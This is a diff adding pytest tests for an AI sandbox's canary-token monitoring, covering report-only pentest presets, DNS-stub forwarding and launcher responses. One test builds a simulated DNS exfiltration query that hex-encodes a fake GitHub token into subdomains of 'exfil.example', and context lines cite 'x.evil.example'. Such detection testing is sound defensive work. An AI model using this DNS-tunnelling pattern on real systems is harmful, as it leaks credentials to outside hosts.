@@ -421,6 +421,88 @@ def test_dns_stub_reports_a_token_in_a_lookup(tmp_path, monkeypatch):
         thread.join(3)
 
 
+
+@pytest.mark.parametrize("decided", [None, "canaries"])
+def test_dns_stub_forwards_a_token_the_runs_canaries_report_lets_pass_and_reports_it(tmp_path, monkeypatch, decided):
+    """canaries=report (the pentest presets, user 2026-12-18: report only, without exception): a lookup with a token is
+    reported with the setting that decided, and goes on as any lookup does (forwarded where DNS is allowed); without it the
+    token stays in the sandbox, as before."""
+    token = c.github_token()
+    control = tmp_path / "control"
+    control.mkdir()
+    (control / rt.CANARY_CONFIG).write_text(json.dumps({"files": [], "names": [
+        [text, "gh", e] for text, e in c.name_forms(token).items()]}))
+    canaries = rt.Canaries.load(control)
+    canaries.reported = lambda name: decided
+    monkeypatch.setattr(rt, "LOG_DIR", tmp_path)
+    upstream = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    upstream.bind(("127.0.0.1", 0))
+    upstream.settimeout(0.2)
+    asked, stop = [], threading.Event()
+
+    def nameserver():
+        while not stop.is_set():
+            try:
+                query, peer = upstream.recvfrom(512)
+            except OSError:
+                continue
+            asked.append(query)
+            upstream.sendto(query[:2] + b"\x81\x83" + query[4:], peer)  # NXDOMAIN, as a real server says
+    with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as probe:
+        probe.bind(("127.0.0.1", 0))
+        port = probe.getsockname()[1]
+    threads = [threading.Thread(target=nameserver, daemon=True),
+               threading.Thread(target=rt.dns_logger, args=(set(), port, stop, None, (), None, canaries,
+                                                            lambda: ["127.0.0.1"], upstream.getsockname()[1]),
+                                daemon=True)]
+    for thread in threads:
+        thread.start()
+    time.sleep(0.2)
+    name = token.encode().hex()[:60] + "." + token.encode().hex()[60:] + ".exfil.example"
+    question = b"".join(bytes([len(p)]) + p.encode() for p in name.split(".")) + b"\0\0\1\0\1"
+    try:
+        with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as client:
+            client.settimeout(3)
+            client.sendto(struct.pack("!HHHHHH", 7, 0x100, 1, 0, 0, 0) + question, ("127.0.0.1", port))
+            assert client.recv(512)[3] & 0xF == 3
+        found = events(control)
+        assert [(e["event"], e["source"], e["canary"], e.get("decided")) for e in found] == [("send", "dns", "gh", decided)]
+        assert len(asked) == (1 if decided else 0)
+    finally:
+        stop.set()
+        for thread in threads:
+            thread.join(3)
+        upstream.close()
+
+
+def test_the_runs_decisions_say_whether_a_canary_token_is_reported_only():
+    """RunDecisions.canaries_reported(HOST, HELD): the setting that lets a token to HOST pass, reported (canaries=report,
+    the run's or its pentest profile's), else None - never where a ruleset, the mode or the policy holds it (HELD)."""
+    assert rt.RunDecisions({"canaries": "report"}, None, None).canaries_reported("x.example") == "canaries"
+    assert rt.RunDecisions({"canaries": "report"}, None, None).canaries_reported("x.example", held=True) is None
+    assert rt.RunDecisions({"canaries": "block"}, None, None).canaries_reported("x.example") is None
+    assert rt.RunDecisions({}, None, None).canaries_reported("x.example") is None
+    assert rt.RunDecisions({"canaries@lab.example": "report"}, None, None).canaries_reported("a.lab.example") == \
+        "canaries@lab.example"
+    profile = {"format": rt.PROFILE_FORMAT, "version": rt.PROFILE_VERSION, "name": "P", "decide": {"canaries": "report"}}
+    assert rt.RunDecisions({}, None, None, profile=profile).canaries_reported("x.example") == "profile:P"
+    scoped = {**profile, "scope": ["lab.example"]}
+    assert rt.RunDecisions({}, None, None, profile=scoped).canaries_reported("other.example") is None
+
+
+def test_the_runs_rules_say_whether_a_ruleset_the_mode_or_the_policy_holds_the_canary_decision():
+    """RunRules.canary_held(): proxy.json "canary" "on_send_by" with a block at the start, then what `sandbox-ai mode`
+    set (settings "canary_block")."""
+    assert rt.RunRules({"canary": {"block": True, "on_send_by": "ruleset r"}}).canary_held() is True
+    assert rt.RunRules({"canary": {"block": True}}).canary_held() is False
+    assert rt.RunRules({"canary": {"block": False, "on_send_by": "mode"}}).canary_held() is False
+    assert rt.RunRules({}).canary_held() is False
+    rules = rt.RunRules({"canary": {"block": True}})
+    rules.settings = {"canary_block": True}
+    assert rules.canary_held() is True
+    rules.settings = {"canary_block": False}
+    assert rules.canary_held() is False
+
 # --- the proxy ------------------------------------------------------------------------------------
 
 class Who:
@@ -689,6 +771,28 @@ def test_a_token_leaving_stops_the_sandbox_by_default(tmp_path):
     report(control, event="send", source="dns", canary="gh", host="x.evil.example", encoding="hex")
     plan.poll()
     assert killed == [signal.SIGTERM]  # once
+    plan.finish()
+
+
+@pytest.mark.parametrize("source", ["proxy", "push", "dns"])
+def test_a_token_the_proxy_reported_by_the_runs_decision_is_reported_not_stopped(tmp_path, source):
+    """canaries=report (the pentest presets, user 2026-12-18): the proxy let the request or the push pass, the DNS stub
+    the lookup, and each says which setting decided ("decided"); the launcher reports it and does not stop the sandbox.
+    A ruleset's or the mode's own on_send stays (the proxy held it too)."""
+    plan, control, logs, notices, killed, runs = armed(tmp_path)
+    report(control, event="send", source=source, where="body", canary="aws", url="https://lab.example/",
+           encoding="plain", decided="canaries")
+    plan.poll()
+    assert killed == [] and runs == [] and len(notices) == 1 and "refused" not in notices[0]
+    records = [json.loads(line) for line in (logs / c.LOG_NAME).read_text().splitlines()]
+    assert records[-1]["action"] == "report" and records[-1]["decided"] == "canaries"
+    plan.finish()
+    (tmp_path / "ruled").mkdir()
+    plan, control, logs, notices, killed, runs = armed(tmp_path / "ruled", [{"name": "r", "canary": {"on_send": "stop"}}])
+    report(control, event="send", source=source, where="body", canary="aws", url="https://lab.example/",
+           decided="canaries")
+    plan.poll()
+    assert killed == [signal.SIGTERM]
     plan.finish()
 
 
